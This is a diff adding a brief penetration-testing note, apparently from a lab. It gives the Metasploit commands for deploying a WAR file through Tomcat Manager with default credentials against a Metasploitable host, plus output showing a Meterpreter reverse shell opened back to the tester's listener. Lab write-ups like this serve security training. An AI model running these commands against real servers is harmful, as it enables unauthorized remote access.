@@ -1,0 +1,20 @@
+# Tomcat Manager WAR upload (Meterpreter)
+Command summary:
+```
+msfconsole -q
+use exploit/multi/http/tomcat_mgr_deploy
+set HttpUsername tomcat
+set HttpPassword tomcat
+set RHOSTS 192.168.100.227
+set RPORT 8180
+set LHOST 10.0.0.1
+set LPORT 4444
+run
+```
+Session evidence:
+```
+Meterpreter session opened (10.0.0.1:4444 -> 192.168.100.227:44170)
+getuid => tomcat55
+sysinfo => Linux metasploitable 2.6.24-16-server (java/linux)
+```
+
